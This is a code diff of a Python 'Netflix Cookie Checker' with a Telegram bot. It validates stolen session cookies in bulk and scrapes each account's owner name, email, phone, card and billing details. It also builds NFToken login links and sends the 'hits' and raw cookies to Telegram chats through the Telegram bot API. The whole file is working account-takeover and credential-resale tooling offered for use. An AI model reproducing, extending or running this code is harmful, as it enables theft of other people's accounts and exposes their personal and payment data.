-        "user_guid": normalize_output_value(info.get("userGuid")),
-    }
-    labels = [
-        ("name", "Name"), ("email", "Email"), ("country", "Country"), ("plan", "Plan"),
-        ("member_since", "Member Since"), ("next_billing", "Next Billing"),
-        ("payment_method", "Payment"), ("card", "Card"), ("phone", "Phone"),
-        ("quality", "Quality"), ("max_streams", "Streams"), ("plan_price", "Price"),
-        ("hold_status", "Hold Status"), ("extra_members", "Extra Member"),
-        ("email_verified", "Email Verified"), ("membership_status", "Membership Status"),
-        ("profiles", "Profiles"), ("user_guid", "User GUID"),
+    txt_fields = (config or {}).get("txt_fields", {})
+    _, plan_label = derive_plan_info(info, is_subscribed)
+    country = normalize_output_value(info.get("countryOfSignup"))
+    country_disp = f"{country} {country_code_to_flag(country)}".strip() if include_country_flag else country
+    mapping = [
+        ("name", "Name", normalize_output_value(info.get("accountOwnerName"))),
+        ("email", "Email", normalize_output_value(info.get("email"))),
+        ("country", "Country", country_disp),
+        ("plan", "Plan", plan_label),
+        ("member_since", "Member Since", format_member_since(info.get("memberSince"))),
+        ("next_billing", "Next Billing", format_display_date(info.get("nextBillingDate"))),
+        ("payment_method", "Payment", normalize_output_value(info.get("paymentMethodType"), na_when_false=True)),
+        ("card", "Card", normalize_output_value(info.get("maskedCard"), unknown_fallback="N/A", na_when_false=True)),
+        ("phone", "Phone", normalize_output_value(info.get("phoneNumber"), unknown_fallback="N/A")),
+        ("quality", "Quality", normalize_output_value(info.get("videoQuality"))),
+        ("max_streams", "Streams", normalize_output_value(info.get("maxStreams"))),
+        ("plan_price", "Price", normalize_output_value(info.get("planPrice"), unknown_fallback="N/A")),
+        ("hold_status", "Hold Status", normalize_output_value(info.get("holdStatus"), unknown_fallback="No")),
+        ("extra_members", "Extra Member", "No"),
+        ("email_verified", "Email Verified", normalize_output_value(info.get("emailVerified"), unknown_fallback="No")),
+        ("membership_status", "Membership Status", normalize_output_value(info.get("membershipStatus"))),
+        ("profiles", "Profiles", normalize_output_value(info.get("profilesDisplay"), unknown_fallback="None")),
+        ("user_guid", "User GUID", normalize_output_value(info.get("userGuid"))),
     ]
     lines = []
-    for key, label in labels:
-        if not is_subscribed and key in free_hidden_fields:
-            continue
-        if key == "card":
-            payment_value = values.get("payment_method", "")
-            if str(payment_value).strip().upper() != "CC":
-                continue
-        if key == "extra_members" and values.get(key) != "Yes":
-            continue
-        if key == "hold_status" and values.get(key) not in {"Yes", "No"}:
-            continue
+    for key, label, val in mapping:
         if txt_fields.get(key, True):
-            rendered_label = label
-            if key == "profiles" and info.get("profileCount"):
-                rendered_label = f"Profiles ({info['profileCount']})"
-            if use_emojis:
-                rendered_label = decorate_notification_label(rendered_label, enabled=True)
-            lines.append(f"{rendered_label}: {values[key]}")
+            lines.append(f"{label}: {val}")
     return lines
 
-def format_cookie_file(info, cookie_content, config, is_subscribed, nftoken_data=None):
-    nftoken_mode = get_nftoken_mode(config)
-    txt_emojis_enabled = should_add_emojis(config, "txt")
-    divider = "-" * 98
-    usable_nftoken = has_usable_nftoken(nftoken_data)
-    lines = [f'''Telegram:\n. https://t.me/Bouliizz\nhttps://t.me/boulizcloudd\n{'HIT' if is_subscribed else 'FREE'} 👇 :''', ""]
-    lines.extend(
-        build_account_detail_lines(
-            config,
-            info,
-            is_subscribed,
-            use_emojis=txt_emojis_enabled,
-            include_country_flag=False,
-        )
-    )
-    if is_subscribed and nftoken_mode != "false" and usable_nftoken:
-        nftoken_links = build_nftoken_links((nftoken_data or {}).get("token"), nftoken_mode)
-        lines.append("")
-        lines.append(divider)
-        lines.append("")
-        lines.append("NFToken DETAILS :👇")
-        lines.append("")
-        lines.append(f"NFToken: {nftoken_data['token']}")
-        for label, link in nftoken_links:
-            rendered_label = render_nftoken_link_label(label, txt_emojis_enabled)
-            lines.append(f"{rendered_label}: {link}")
-        if isinstance(nftoken_data, dict) and nftoken_data.get("expires_at_utc"):
-            valid_till_label = decorate_notification_label("Valid Till (UTC)", enabled=txt_emojis_enabled)
-            lines.append(f"{valid_till_label}: {nftoken_data['expires_at_utc']}")
-    lines.append("")
-    lines.append(divider)
-    lines.append("")
-    lines.append("Checker")
-    lines.append("Netflix COOKIE :👇")
-    lines.append("")
-    lines.append(cookie_content.strip())
-    lines.append("")
-    return "\n".join(lines)
-
-def build_notification_details(config, info, is_subscribed, output_filename):
-    status = "Subscribed" if is_subscribed else "Working (No Subscription)"
-    if not is_subscribed:
-        _, normalized_plan_label = derive_plan_info(info, is_subscribed)
-        profiles_value = normalize_output_value(info.get("profilesDisplay"))
-        profile_count = info.get("profileCount")
-        profile_label = f"Profiles ({profile_count})" if profile_count else "Profiles"
-        lines = [
-            f"Name: {normalize_output_value(info.get('accountOwnerName'))}",
-            f"Email: {normalize_output_value(info.get('email'))}",
-            f"Country: {format_country_with_flag(info.get('countryOfSignup'))}",
-            f"Plan: {normalize_output_value(normalized_plan_label)}",
-            f"Email Verified: {normalize_output_value(info.get('emailVerified'))}",
-            f"{profile_label}: {profiles_value}",
-            f"User GUID: {normalize_output_value(info.get('userGuid'))}",
-        ]
-    else:
-        lines = build_account_detail_lines(config, info, is_subscribed)
-    return [f"Status: {status}"] + lines
-
 def _escape_html(text):
-    return (
-        str(text)
-        .replace("&", "&amp;")
-        .replace("<", "&lt;")
-        .replace(">", "&gt;")
-    )
-
-NOTIFICATION_LABEL_EMOJIS = {
-    "Status": "📌", "Name": "👤", "Email": "📧", "Country": "🌍", "Plan": "📦",
-    "Member Since": "📅", "Next Billing": "🗓️", "Payment": "💳", "Card": "💳",
-    "Phone": "📱", "Quality": "🎞️", "Streams": "📺", "Price": "💰", "Hold Status": "⏸️",
-    "Extra Member": "👥", "Email Verified": "✅", "Membership Status": "🛡️",
-    "Profiles": "🎭", "User GUID": "🆔", "Valid Till": "⏳", "Valid Till (UTC)": "⏳",
-}
-
-def decorate_notification_label(label, enabled=True):
-    if not enabled:
-        return str(label or "")
-    normalized = decode_netflix_value(label) or str(label or "").strip()
-    if normalized.startswith("Profiles ("):
-        normalized = "Profiles"
-    emoji = NOTIFICATION_LABEL_EMOJIS.get(normalized)
-    if emoji:
-        return f"{emoji} {label}"
-    return label
-
-def render_nftoken_link_label(label, use_emojis):
-    return decode_netflix_value(label) or str(label or "")
-
-# ----------------------------------------------------------------------
-# Telegram messaging (revamped, only for subscribed accounts)
-# ----------------------------------------------------------------------
-def build_telegram_inline_keyboard(nftoken_data, nftoken_mode):
-    if not has_usable_nftoken(nftoken_data):
-        return None
-    token = nftoken_data.get("token")
-    if not token:
-        return None
-    buttons = []
-    if nftoken_mode == "pc":
-        buttons.append([{"text": "🖥️ PC Login", "url": f"https://www.netflix.com/login?nftoken={token}"}])
-    elif nftoken_mode == "mobile":
-        buttons.append([{"text": "📱 Phone Login", "url": f"https://www.netflix.com/unsupported?nftoken={token}"}])
-    else:
-        buttons.append([
-            {"text": "📱 Phone Login", "url": f"https://www.netflix.com/unsupported?nftoken={token}"},
-            {"text": "🖥️ PC Login", "url": f"https://www.netflix.com/login?nftoken={token}"}
-        ])
-        buttons.append([{"text": "📺 TV Login", "url": f"https://www.netflix.com/tv8?nftoken={token}"}])
-    return {"inline_keyboard": buttons}
-
-def build_telegram_full_message(config, info, is_subscribed, output_filename, nftoken_data=None, use_emojis=True):
-    if not is_subscribed:
-        return "FREE account (not sent)", None
-    plan_key, plan_label = derive_plan_info(info, is_subscribed)
-    country = normalize_output_value(info.get("countryOfSignup")) or "UNKNOWN"
-    country_flag = country_code_to_flag(country)
-    country_display = f"{country} {country_flag}".strip() if country_flag else country
-    def fmt(value, default="N/A"):
-        v = normalize_output_value(value, unknown_fallback=default, na_when_false=True)
-        return v if v not in (None, "N/A", "UNKNOWN") else default
-    name = _escape_html(fmt(info.get("accountOwnerName"), "Unknown"))
-    email = _escape_html(fmt(info.get("email"), "Unknown"))
-    plan = _escape_html(plan_label)
-    price = _escape_html(fmt(info.get("planPrice"), "N/A"))
-    member_since = _escape_html(format_member_since(info.get("memberSince")) or "N/A")
-    next_billing = _escape_html(format_display_date(info.get("nextBillingDate")) or "N/A")
-    payment = _escape_html(fmt(info.get("paymentMethodType"), "N/A"))
-    card = fmt(info.get("maskedCard"), "")
-    quality = _escape_html(fmt(info.get("videoQuality"), "Unknown"))
-    streams = _escape_html(fmt(info.get("maxStreams"), "?"))
-    profiles = _escape_html(fmt(info.get("profilesDisplay"), "None"))
-    active_status = "✅ Yes" if not is_on_hold_account(info) else "❌ No (On Hold)"
-    card_display = ""
-    if payment.upper() == "CC" and card and card != "N/A":
-        card_display = _escape_html(f" •••• {card[-4:]}" if len(card) >= 4 else f" •••• {card}")
-    elif payment not in ("N/A", "Unknown"):
-        card_display = f" ({payment})"
-    lines = [
-        f"<b>✨ {plan.upper()} ACCOUNT ACCESS</b>",
-        "━━━━━━━━━━━━━━━━━━",
-        f"<blockquote><i>👤 <b>User:</b> <code>{name}</code></i></blockquote>",
-        f"<blockquote><i>🚩 <b>Country:</b> {country_display}</i></blockquote>",
-        f"<blockquote><i>💳 <b>Plan:</b> <code>{plan}</code></i></blockquote>",
-        f"<blockquote><i>💰 <b>Price:</b> <code>{price}</code></i></blockquote>",
-        f"<blockquote><i>📅 <b>Created:</b> {member_since}</i></blockquote>",
-        f"<blockquote><i>⏳ <b>Expiry:</b> {next_billing}</i></blockquote>",
-        f"<blockquote><i>💳 <b>Method:</b> {payment} {card_display}</i></blockquote>",
-        f"<blockquote><i>🎬 <b>Quality:</b> <code>{quality}</code></i></blockquote>",
-        f"<blockquote><i>📱 <b>Screens:</b> {streams}</i></blockquote>",
-        f"<blockquote><i>👥 <b>Profiles:</b> {profiles}</i></blockquote>",
-        f"<blockquote><i>🟢 <b>Status:</b> {active_status}</i></blockquote>",
-        "━━━━━━━━━━━━━━━━━━",
-        f"👨‍💻 <b>Dev:</b> <a href='https://t.me/Bouliizz'>Bouliizz</a> | <a href='https://t.me/boulizcloudd'>Enjoy</a>"
-    ]
-    nftoken_mode = get_nftoken_mode(config)
-    keyboard = build_telegram_inline_keyboard(nftoken_data, nftoken_mode) if has_usable_nftoken(nftoken_data) else None
-    return "\n".join(lines), keyboard
-
-def send_telegram(bot_token, chat_id, message_text, file_name=None, file_content=None, reply_markup=None):
-    if not bot_token or not chat_id:
-        return
-    try:
-        if file_name and file_content:
-            url = f"https://api.telegram.org/bot{bot_token}/sendDocument"
-            files = {"document": (file_name, file_content.encode("utf-8"), "text/plain")}
-            data = {"chat_id": chat_id, "caption": message_text, "parse_mode": "HTML"}
-            if reply_markup:
-                data["reply_markup"] = json.dumps(reply_markup)
-            requests.post(url, data=data, files=files, timeout=20)
-        else:
-            url = f"https://api.telegram.org/bot{bot_token}/sendMessage"
-            payload = {
-                "chat_id": chat_id,
-                "text": message_text,
-                "parse_mode": "HTML",
-                "disable_web_page_preview": True
-            }
-            if reply_markup:
-                payload["reply_markup"] = json.dumps(reply_markup)
-            requests.post(url, json=payload, timeout=20)
-    except Exception:
-        pass
-
-def send_notifications(config, info, is_subscribed, output_filename, formatted_cookie, raw_cookie_content, nftoken_data=None):
-    if not is_subscribed:
-        return
-    notifications = config.get("notifications", {})
-    telegram_cfg = notifications.get("telegram", {})
-    if not telegram_cfg.get("enabled"):
-        return
-    telegram_mode = str(telegram_cfg.get("mode", "full")).lower()
-    plan_key, _ = derive_plan_info(info, is_subscribed)
-    if not is_plan_allowed_for_notifications(telegram_cfg, plan_key):
-        return
-    notification_emojis_enabled = should_add_emojis(config, "webhook")
-    usable_nftoken = has_usable_nftoken(nftoken_data)
-    if telegram_mode == "cookie":
-        msg, _ = build_telegram_full_message(
-            config, info, is_subscribed, output_filename, None,
-            use_emojis=notification_emojis_enabled
-        )
-        send_telegram(
-            telegram_cfg.get("bot_token", ""),
-            telegram_cfg.get("chat_id", ""),
-            msg,
-            output_filename,
-            raw_cookie_content,
-            reply_markup=None
-        )
-    elif telegram_mode == "nftoken":
-        if usable_nftoken:
-            msg, keyboard = build_telegram_full_message(
-                config, info, is_subscribed, output_filename, nftoken_data,
-                use_emojis=notification_emojis_enabled
-            )
-            send_telegram(
-                telegram_cfg.get("bot_token", ""),
-                telegram_cfg.get("chat_id", ""),
-                msg,
-                reply_markup=keyboard
-            )
-    else:
-        msg, keyboard = build_telegram_full_message(
-            config, info, is_subscribed, output_filename, nftoken_data,
-            use_emojis=notification_emojis_enabled
-        )
-        send_telegram(
-            telegram_cfg.get("bot_token", ""),
-            telegram_cfg.get("chat_id", ""),
-            msg,
-            output_filename,
-            formatted_cookie,
-            reply_markup=keyboard
-        )
-
-# ----------------------------------------------------------------------
-# New helpers for output structure and active subscriptions
-# ----------------------------------------------------------------------
-def get_timestamp_folder():
-    return datetime.now().strftime('%Y%m%d_%H%M%S')
+    return str(text).replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;")
 
 def is_active_subscription(info):
-    next_billing = info.get('nextBillingDate')
+    next_billing = info.get("nextBillingDate")
     if not next_billing:
         return False
     parsed = parse_localized_date(next_billing)
-    if parsed is None:
-        return False
-    return parsed.date() > datetime.now().date()
+    return parsed.date() > datetime.now().date() if parsed else False
 
 def get_account_page(session, proxy=None, request_timeout=15, fallback_account_page=False):
     headers = {
-        "User-Agent": (
-            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
-            "AppleWebKit/537.36 (KHTML, like Gecko) "
-            "Chrome/124.0.0.0 Safari/537.36"
-        ),
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
         "Accept-Encoding": "identity",
     }
-    membership_url = "https://www.netflix.com/account/membership"
-    response = session.get(membership_url, headers=headers, proxies=proxy, timeout=request_timeout)
+    response = session.get("https://www.netflix.com/account/membership", headers=headers, proxies=proxy, timeout=request_timeout)
     if response.status_code == 200 and response.text:
-        primary_info = extract_info(response.text)
-        if not fallback_account_page or has_complete_account_info(primary_info):
-            return response.text, response.status_code, primary_info
-        fallback_info = None
-        try:
-            fallback_response = session.get(
-                "https://www.netflix.com/YourAccount",
-                headers=headers,
-                proxies=proxy,
-                timeout=request_timeout,
-            )
-            if fallback_response.status_code == 200 and fallback_response.text:
-                fallback_info = extract_info(fallback_response.text)
-        except Exception:
-            fallback_info = None
-        return response.text, response.status_code, merge_info(primary_info, fallback_info)
+        return response.text, response.status_code, extract_info(response.text)
     return response.text, response.status_code, None
-
-def print_status_message(status, cookie_file, country=None, plan=None, reason=None):
-    color_codes = {
-        "success": "\033[33m",
-        "free": "\033[34m",
-        "duplicate": "\033[35m",
-        "failed": "\033[31m",
-        "error": "\033[31m",
-    }
-    reset_code = "\033[0m"
-    details = []
-    if country:
-        details.append(f"Country: {country}")
-    if plan:
-        details.append(f"Plan: {plan}")
-    detail_text = f" [{' | '.join(details)}]" if details else ""
-    if status == "success":
-        print(f"> {color_codes[status]}Login successful with {cookie_file}{detail_text}. Moved to output folder!{reset_code}")
-    elif status == "free":
-        print(f"> {color_codes[status]}Login successful with {cookie_file}{detail_text}. But no active subscription. Moved to output/Free folder!{reset_code}")
-    elif status == "failed":
-        reason_text = f" Reason: {reason}." if reason else ""
-        print(f"> {color_codes[status]}Login failed with {cookie_file}.{reason_text} Moved to failed folder!{reset_code}")
-    elif status == "duplicate":
-        print(f"> {color_codes[status]}Duplicate email found with {cookie_file}. Moved to output/Duplicate folder!{reset_code}")
-    elif status == "error":
-        reason_text = f" Reason: {reason}." if reason else ""
-        print(f"> {color_codes[status]}Error occurred with {cookie_file}.{reason_text} Moved to broken folder!{reset_code}")
-
-def describe_http_error(status_code):
-    descriptions = {
-        403: "HTTP 403 Forbidden",
-        429: "HTTP 429 Rate Limited",
-        500: "HTTP 500 Server Error",
-        502: "HTTP 502 Bad Gateway",
-        503: "HTTP 503 Service Unavailable",
-        504: "HTTP 504 Gateway Timeout",
-    }
-    return descriptions.get(status_code, f"HTTP {status_code}")
 
 def render_fancy_dashboard(counts, plan_counts, plan_labels, cookies_left, cookies_total, colored=True, start_time=None, last_hit_info=None, num_threads=30):
     border_color = "\033[90m"
-    progress_color = "\033[92m"
-    value_color = "\033[93m"
-    label_color = "\033[94m"
-    premium_color = "\033[95m"
-    standard_color = "\033[96m"
-    std_ads_color = "\033[94m"
-    basic_color = "\033[92m"
-    mobile_color = "\033[92m"
-    free_color = "\033[37m"
-    active_color = "\033[32;1m"
-    bad_color = "\033[91m"
-    error_color = "\033[91m"
-    unknown_color = "\033[93m"
-
     processed = cookies_total - cookies_left
     percent = (processed / cookies_total) * 100 if cookies_total else 0
-    progress_bar_length = 50
-    filled = int(progress_bar_length * percent / 100)
-    bar = "█" * filled + "░" * (progress_bar_length - filled)
-
-    cpm_display = "N/A"
-    elapsed_display = "00:00:00"
-    remaining_display = "N/A"
-    if start_time:
-        elapsed_seconds = (datetime.now() - start_time).total_seconds()
-        elapsed_display = str(timedelta(seconds=int(elapsed_seconds)))
-        if elapsed_seconds > 0:
-            cpm_display = int(processed / elapsed_seconds * 60)
-            if cookies_left > 0 and cpm_display > 0:
-                remaining_seconds = (cookies_left / cpm_display) * 60
-                remaining_display = str(timedelta(seconds=int(remaining_seconds)))
-
-    top_line = border_color + "╔" + "═" * 98 + "╗" + "\033[0m"
-    bottom_line = border_color + "╚" + "═" * 98 + "╝" + "\033[0m"
-    lines = [
-        top_line,
-        border_color + "║" + "               Netflix Cookie Checker" + " " * 46 + "║" + "\033[0m",
-        border_color + "╠" + "═" * 98 + "╣" + "\033[0m",
-        border_color + "║ ┌" + "─" * 96 + "┐ ║" + "\033[0m",
-        border_color + "║ │ 📊 PROGRESS" + " " * 86 + "│ ║" + "\033[0m",
-        border_color + f"║ │ {progress_color}{bar}{value_color}  {percent:.0f}%{' ' * (86 - len(bar) - 5)}│ ║" + "\033[0m",
-        border_color + f"║ │ {value_color}{processed:,}{label_color} / {value_color}{cookies_total:,}{label_color} checked{' ' * (86 - len(f'{processed:,} / {cookies_total:,} checked'))}│ ║" + "\033[0m",
-        border_color + "║ └" + "─" * 96 + "┘ ║" + "\033[0m",
-        border_color + "║ ┌" + "─" * 96 + "┐ ║" + "\033[0m",
-        border_color + "║ │ 🚀 PERFORMANCE" + " " * 83 + "│ ║" + "\033[0m",
-        border_color + f"║ │ CPM      : {value_color}{cpm_display}{label_color}{' ' * (86 - len(f'CPM      : {cpm_display}'))}│ ║" + "\033[0m",
-        border_color + f"║ │ ELAPSED  : {value_color}{elapsed_display}{label_color}{' ' * (86 - len(f'ELAPSED  : {elapsed_display}'))}│ ║" + "\033[0m",
-        border_color + f"║ │ REMAINING: {value_color}{remaining_display}{label_color}{' ' * (86 - len(f'REMAINING: {remaining_display}'))}│ ║" + "\033[0m",
-        border_color + "║ └" + "─" * 96 + "┘ ║" + "\033[0m",
-        border_color + "║ ┌" + "─" * 96 + "┐ ║" + "\033[0m",
-        border_color + "║ │ 💎 HITS & BAD" + " " * 84 + "│ ║" + "\033[0m",
-    ]
-    total_hits = counts.get("hits", 0) + counts.get("free", 0)
-    lines.append(border_color + f"║ │ TOTAL HITS    : {value_color}{total_hits:,}{label_color}{' ' * (86 - len(f'TOTAL HITS    : {total_hits:,}'))}│ ║" + "\033[0m")
-    plan_order = ["premium", "standard", "standard_with_ads", "basic", "mobile", "free"]
-    plan_colors = {
-        "premium": premium_color, "standard": standard_color, "standard_with_ads": std_ads_color,
-        "basic": basic_color, "mobile": mobile_color, "free": free_color,
-    }
-    for plan_key in plan_order:
-        if plan_key in plan_counts and plan_counts[plan_key] > 0:
-            count_val = plan_counts[plan_key]
-            label_plan = plan_labels.get(plan_key, plan_key.capitalize())
-            color = plan_colors.get(plan_key, value_color)
-            lines.append(border_color + f"║ │ ├─ {label_plan:<12}: {color}{count_val:,}{label_color}{' ' * (86 - len(f'├─ {label_plan:<12}: {count_val:,}'))}│ ║" + "\033[0m")
-    active_subs = counts.get("hits", 0) - counts.get("on_hold", 0)
-    lines.append(border_color + f"║ │ ⏰ Active Subs : {active_color}{active_subs:,}{label_color}{' ' * (86 - len(f'⏰ Active Subs : {active_subs:,}'))}│ ║" + "\033[0m")
-    lines.append(border_color + f"║ │ BAD ACCOUNTS  : {bad_color}{counts.get('bad', 0):,}{label_color}{' ' * (86 - len(f'BAD ACCOUNTS  : {counts.get('bad', 0):,}'))}│ ║" + "\033[0m")
-    lines.append(border_color + f"║ │ ERRORS        : {error_color}{counts.get('errors', 0):,}{label_color}{' ' * (86 - len(f'ERRORS        : {counts.get('errors', 0):,}'))}│ ║" + "\033[0m")
-    unknown_count = counts.get("unknown", 0)
-    lines.append(border_color + f"║ │ UNKNOWN       : {unknown_color}{unknown_count:,}{label_color}{' ' * (86 - len(f'UNKNOWN       : {unknown_count:,}'))}│ ║" + "\033[0m")
-    lines.append(border_color + "║ └" + "─" * 96 + "┘ ║" + "\033[0m")
-    if last_hit_info:
-        lines.append(border_color + "║ ┌" + "─" * 96 + "┐ ║" + "\033[0m")
-        display_hit = last_hit_info[:94] + ".." if len(last_hit_info) > 96 else last_hit_info
-        lines.append(border_color + f"║ │ 🔥 LAST HIT{value_color} {display_hit}{label_color}{' ' * (86 - len(display_hit))}│ ║" + "\033[0m")
-        lines.append(border_color + "║ └" + "─" * 96 + "┘ ║" + "\033[0m")
-    lines.append(border_color + "║ ┌" + "─" * 96 + "┐ ║" + "\033[0m")
-    lines.append(border_color + "║ │ ⚙️ SYSTEM" + " " * 89 + "│ ║" + "\033[0m")
-    pid = os.getpid()
-    lines.append(border_color + f"║ │ THREADS : {value_color}{num_threads}{label_color}{' ' * (86 - len(f'THREADS : {num_threads}'))}│ ║" + "\033[0m")
-    lines.append(border_color + f"║ │ PID     : {value_color}{pid}{label_color}{' ' * (86 - len(f'PID     : {pid}'))}│ ║" + "\033[0m")
-    lines.append(border_color + "║ └" + "─" * 96 + "┘ ║" + "\033[0m")
-    lines.append(bottom_line)
+    bar = "█" * int(50 * percent / 100) + "░" * (50 - int(50 * percent / 100))
+    bad_str = f"BAD ACCOUNTS  : {counts.get('bad', 0):,}"
+    err_str = f"ERRORS        : {counts.get('errors', 0):,}"
+    unk_str = f"UNKNOWN       : {counts.get('unknown', 0):,}"
     clear_screen()
-    for line in lines:
-        print(color_text(line, border_color, colored))
+    print(color_text(f"Progress: [{bar}] {percent:.0f}% ({processed}/{cookies_total})", border_color, colored))
+    print(f"{bad_str} | {err_str} | {unk_str}")
 
 def get_cookie_tasks_from_source(source_path):
     tasks = []
     if os.path.isfile(source_path):
         try:
             with open(source_path, "r", encoding="utf-8", errors="ignore") as f:
-                content = f.read()
-            bundles = extract_netflix_cookie_bundles(content)
-            if not bundles:
-                tasks.append({"kind": "missing_cookies", "cookie_file": os.path.basename(source_path), "cookie_path": source_path})
-                return tasks
-            total = len(bundles)
+                bundles = extract_netflix_cookie_bundles(f.read())
             for b in bundles:
                 tasks.append({
                     "kind": "bundle",
                     "cookie_file": os.path.basename(source_path),
                     "cookie_path": source_path,
                     "bundle": b,
-                    "bundle_index": b.get("index", 1),
-                    "bundle_total": total,
-                    "bundle_file": build_bundle_filename(os.path.basename(source_path), b.get("index", 1), total),
-                    "bundle_label": build_bundle_display_name(os.path.basename(source_path), b.get("index", 1), total),
-                    "remove_source_during_result": total <= 1,
+                    "bundle_label": build_bundle_display_name(os.path.basename(source_path), b.get("index", 1), len(bundles)),
                 })
         except Exception:
-            tasks.append({"kind": "read_error", "cookie_file": os.path.basename(source_path), "cookie_path": source_path})
-        return tasks
+            pass
     elif os.path.isdir(source_path):
         for root, _, files in os.walk(source_path):
             for fname in sorted(files):
@@ -2381,77 +1072,56 @@ def get_cookie_tasks_from_source(source_path):
                 path = os.path.join(root, fname)
                 try:
                     with open(path, "r", encoding="utf-8", errors="ignore") as f:
-                        content = f.read()
-                    bundles = extract_netflix_cookie_bundles(content)
-                    if not bundles:
-                        tasks.append({"kind": "missing_cookies", "cookie_file": fname, "cookie_path": path})
-                        continue
-                    total = len(bundles)
+                        bundles = extract_netflix_cookie_bundles(f.read())
                     for b in bundles:
                         tasks.append({
                             "kind": "bundle",
                             "cookie_file": fname,
                             "cookie_path": path,
                             "bundle": b,
-                            "bundle_index": b.get("index", 1),
-                            "bundle_total": total,
-                            "bundle_file": build_bundle_filename(fname, b.get("index", 1), total),
-                            "bundle_label": build_bundle_display_name(fname, b.get("index", 1), total),
-                            "remove_source_during_result": total <= 1,
+                            "bundle_label": build_bundle_display_name(fname, b.get("index", 1), len(bundles)),
                         })
                 except Exception:
-                    tasks.append({"kind": "read_error", "cookie_file": fname, "cookie_path": path})
-        return tasks
-    return []
+                    continue
+    return tasks
 
 # ----------------------------------------------------------------------
-# Render.com Telegram Bot Integration (Active Hits Only + Selector UI)
+# Render.com Telegram Bot (ENV: BOT_TOKEN, ADMIN_IDS, RENDER_THREADS)
 # ----------------------------------------------------------------------
 USER_SETUP_CONFIG = {
     "txt_fields": {
-        "name": True,
-        "email": True,
-        "max_streams": True,
-        "plan_price": True,
-        "plan": True,
-        "country": True,
-        "member_since": True,
-        "next_billing": True,
-        "extra_members": True,
-        "payment_method": True,
-        "card": False,
-        "phone": False,
-        "quality": True,
-        "hold_status": True,
-        "email_verified": False,
-        "membership_status": True,
-        "profiles": True,
-        "user_guid": False,
+        "name": True, "email": True, "max_streams": True, "plan_price": True,
+        "plan": True, "country": True, "member_since": True, "next_billing": True,
+        "extra_members": True, "payment_method": True, "card": False, "phone": False,
+        "quality": True, "hold_status": True, "email_verified": False,
+        "membership_status": True, "profiles": True, "user_guid": False,
     },
     "nftoken": "both",
     "add_emojis": "webhook",
-    "notifications": {
-        "telegram": {
-            "enabled": False,
-            "bot_token": "",
-            "chat_id": "",
-            "mode": "full",
-            "plans": "premium",
-        }
-    },
+    "notifications": {"telegram": {"enabled": False, "bot_token": "", "chat_id": "", "mode": "full", "plans": "premium"}},
     "display": {"mode": "full"},
     "retries": {"error_proxy_attempts": 3, "nftoken_attempts": 1},
-    "performance": {
-        "request_timeout_seconds": 15,
-        "fallback_account_page": False,
-        "retry_incomplete_info": False,
-        "nftoken_for_free": False,
-    },
+    "performance": {"request_timeout_seconds": 15, "fallback_account_page": False, "retry_incomplete_info": False, "nftoken_for_free": False},
 }
 
 BOT_CACHE = {}
 BOT_CACHE_LOCK = threading.Lock()
 BOT_CACHE_FILE = os.path.join("Results", "bot_hits_cache.json")
+
+def get_admin_ids():
+    raw = (os.environ.get("ADMIN_IDS") or "").strip()
+    if not raw:
+        return set()
+    ids = set()
+    for part in re.split(r"[,\s;]+", raw):
+        part = part.strip()
+        if part.isdigit():
+            ids.add(int(part))
+    return ids
+
+def is_admin(user_id):
+    admins = get_admin_ids()
+    return True if not admins else (user_id in admins)
 
 def load_bot_cache():
     global BOT_CACHE
@@ -2508,12 +1178,13 @@ def tg_edit_message(token, chat_id, message_id, text, reply_markup=None):
     tg_api(token, "editMessageText", payload)
 
 def register_bot_commands(token):
-    commands = [
-        {"command": "start", "description": "Open welcome menu & clear old cache"},
-        {"command": "hits", "description": "View cached active hits"},
-        {"command": "clearcache", "description": "Remove old bot hit cache"},
-    ]
-    tg_api(token, "setMyCommands", {"commands": commands})
+    tg_api(token, "setMyCommands", {
+        "commands": [
+            {"command": "start", "description": "Welcome menu & clear old cache"},
+            {"command": "hits", "description": "Browse cached active hits"},
+            {"command": "clearcache", "description": "Remove old bot hit cache (Admin)"},
+        ]
+    })
 
 def build_welcome_message():
     return (
@@ -2522,7 +1193,7 @@ def build_welcome_message():
         "• Send a <b>.txt</b> or <b>.zip</b> cookie file to check account-by-account.\n"
         "• Skips <b>Free</b>, <b>Duplicate</b>, and <b>Expired</b> accounts.\n"
         "• Stores &amp; shows <b>Active Subscribed Hits</b> only.\n"
-        "• Select any hit to view details + <b>TV / PC / Mobile</b> NFToken login."
+        "• Select any hit for details + <b>TV / PC / Mobile</b> NFToken login."
     )
 
 def build_welcome_keyboard():
@@ -2546,13 +1217,11 @@ def build_hits_selector_keyboard(hit_ids, page=0, page_size=6):
     rows = []
     with BOT_CACHE_LOCK:
         for hid in chunk:
-            item = BOT_CACHE.get(hid, {})
-            info = item.get("info", {})
+            info = (BOT_CACHE.get(hid) or {}).get("info", {})
             email = info.get("email") or "unknown"
             country = info.get("countryOfSignup") or "??"
             _, plan_label = derive_plan_info(info, True)
-            label = f"{country} | {plan_label} | {email[:22]}"
-            rows.append([{"text": label, "callback_data": f"hit:{hid}"}])
+            rows.append([{"text": f"{country} | {plan_label} | {email[:22]}", "callback_data": f"hit:{hid}"}])
     nav = []
     if page > 0:
         nav.append({"text": "⬅️ Prev", "callback_data": f"menu:hits:{page - 1}"})
@@ -2567,12 +1236,7 @@ def build_hit_detail_view(item):
     info = item.get("info", {})
     cfg = merge_config(DEFAULT_CONFIG, USER_SETUP_CONFIG)
     _, plan_label = derive_plan_info(info, True)
-    country = normalize_output_value(info.get("countryOfSignup")) or "UNKNOWN"
-    flag = country_code_to_flag(country)
-    country_display = f"{country} {flag}".strip() if flag else country
-    detail_lines = build_account_detail_lines(cfg, info, True, use_emojis=True, include_country_flag=False)
-    escaped_lines = [_escape_html(line) for line in detail_lines]
-
+    lines = [_escape_html(x) for x in build_account_detail_lines(cfg, info, True, use_emojis=True, include_country_flag=True)]
     nft_data = item.get("nftoken") or {}
     token = nft_data.get("token")
     buttons = []
@@ -2581,33 +1245,23 @@ def build_hit_detail_view(item):
             {"text": "📱 Mobile Login", "url": f"https://www.netflix.com/unsupported?nftoken={token}"},
             {"text": "🖥️ PC Login", "url": f"https://www.netflix.com/login?nftoken={token}"},
         ])
-        buttons.append([
-            {"text": "📺 TV Login", "url": f"https://www.netflix.com/tv8?nftoken={token}"},
-        ])
